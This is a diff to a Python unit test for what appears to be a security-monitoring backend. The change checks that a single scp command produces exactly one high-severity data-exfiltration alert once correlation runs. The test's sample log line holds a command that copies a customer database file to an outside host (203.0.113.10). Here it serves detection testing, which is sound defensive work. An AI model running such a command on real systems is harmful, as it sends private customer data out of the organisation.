@@ -2087,8 +2087,9 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertEqual(incidents[0]["ip"], "192.168.56.102")
         self.assertEqual(incidents[0]["user"], "socuser")
 
-    def test_scp_command_emits_data_exfiltration_attempt(self):
+    def test_single_scp_without_privilege_escalation_emits_only_exfil_attempt(self):
         self.reset_runtime_state()
+        emitted_alerts = []
         event = parse_line(
             "2026-04-26T18:24:00.498504+01:00 host bash[4006]: "
             "socuser: COMMAND=scp /tmp/customer.db backup@203.0.113.10:/drop/"
@@ -2096,9 +2097,19 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertIsNotNone(event)
 
         add_event(event)
-        alerts_by_type = {alert["type"]: alert for alert in process_event(event)}
+        for alert in process_event(event):
+            correlated_alerts = correlation.correlate_alert(alert)
+            emitted_alerts.extend([alert] + correlated_alerts)
+
+        alerts_by_type = {alert["type"]: alert for alert in emitted_alerts}
+        exfil_alert_types = {
+            alert["type"]
+            for alert in emitted_alerts
+            if "EXFILTRATION" in alert["type"]
+        }
 
         self.assertIn("DATA_EXFILTRATION_ATTEMPT", alerts_by_type)
+        self.assertEqual(exfil_alert_types, {"DATA_EXFILTRATION_ATTEMPT"})
         self.assertEqual(alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["severity"], "HIGH")
         self.assertEqual(
             alerts_by_type["DATA_EXFILTRATION_ATTEMPT"]["command"],
